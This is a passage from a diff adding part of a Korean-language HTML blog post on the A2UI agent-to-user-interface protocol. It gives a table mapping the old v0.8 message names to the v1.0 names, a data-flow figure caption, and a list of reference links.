+        <p>저도 처음엔 다른 글에서 본 <code>surfaceUpdate</code>·<code>beginRendering</code>이 지금 이름인 줄 알았습니다. 이 둘은 2025년 첫 공개 때(v0.8)의 이름이고 v0.8은 더는 고치지 않는 옛 판(deprecated)입니다. 옛 글을 읽을 때는 아래 표로 옮겨 읽으면 됩니다.</p>
+        <details>
+          <summary>옛 이름(v0.8) ↔ 지금 이름(v1.0) 대응표와 옛 흐름도</summary>
+          <table class="au-map">
+            <tr><th>v0.8</th><th>v1.0</th><th>하는 일</th></tr>
+            <tr><td>beginRendering</td><td>createSurface</td><td>화면 한 칸 열기(옛날엔 "이제 그려도 돼" 신호였다)</td></tr>
+            <tr><td>surfaceUpdate</td><td>updateComponents</td><td>부품 목록 보내기</td></tr>
+            <tr><td>dataModelUpdate</td><td>updateDataModel</td><td>값 보내기</td></tr>
+            <tr><td>userAction</td><td>action</td><td>누른 것을 에이전트에 알리기</td></tr>
+          </table>
+          <figure>
+            <a href="/post-assets/a2ui-agent-to-user-interface/dataflow-v08.webp" target="_blank" rel="noopener"><img src="/post-assets/a2ui-agent-to-user-interface/dataflow-v08.webp" alt="v0.8 이름으로 그린 서버와 클라이언트 사이 데이터 흐름 순서도" loading="lazy"></a>
+            <figcaption class="au-cap">2025년 소개 글의 흐름도. 서버가 SSE로 JSONL을 흘려보내고, 클라이언트가 쌓아 두었다가 그리며, 사용자 동작은 따로 A2A 메시지로 돌아갑니다. 그림 속 메시지 이름은 v0.8 것입니다. 출처: <a href="https://developers.googleblog.com/introducing-a2ui-an-open-project-for-agent-driven-interfaces/">Introducing A2UI</a>(2025-12-15)</figcaption>
+          </figure>
+        </details>
+      </div>
+    </div>
+  </section>
+
+  <section class="au-sec au-end">
+    <div class="au-wrap">
+      <div class="au-refs">
+        <h2>참고 자료</h2>
+        <ul>
+          <li><a href="https://developers.googleblog.com/a2ui-10-build-delightful-fast-reliable-agentic-experiences/">A2UI 1.0: Build delightful, fast, reliable, agentic experiences</a> — Google Developers Blog, 2026-11-11</li>
+          <li><a href="https://github.com/a2ui-project/a2ui/blob/main/specification/v1_0/docs/a2ui_protocol.md">A2UI Protocol v1.0 스펙</a> — 메시지 종류, 인접 리스트, 데이터 연결, action</li>
+          <li><a href="https://github.com/a2ui-project/a2ui">a2ui-project/a2ui</a> — README, Basic 카탈로그, 릴리스</li>
+          <li><a href="https://developers.googleblog.com/introducing-a2ui-an-open-project-for-agent-driven-interfaces/">Introducing A2UI: An open project for agent-driven interfaces</a> — 2025-12-15</li>
+          <li><a href="https://developers.googleblog.com/a2ui-v0-9-generative-ui/">A2UI v0.9: The New Standard for Portable, Framework-Agnostic Generative UI</a> — 2026-04-17</li>
+          <li><a href="https://developers.googleblog.com/a2ui-and-mcp-apps/">A2UI and MCP Apps</a> — 2026-06-17</li>
+          <li><a href="https://github.com/a2ui-project/a2ui/blob/main/specification/v0_9/docs/evolution_guide.md">v0.8 → v0.9 evolution guide</a> — 옛 메시지 이름 대응</li>
+          <li><a href="https://github.com/a2ui-project/a2ui/tree/main/specification/proposals/express">A2UI Express 제안</a> — 짧은 생성 형식</li>
+          <li><a href="https://modelcontextprotocol.io/seps/1865-mcp-apps-interactive-user-interfaces-for-mcp">SEP-1865 MCP Apps</a> — iframe 기반 MCP 화면 확장</li>
+        </ul>
+      </div>
+    </div>
+  </section>
+</div>
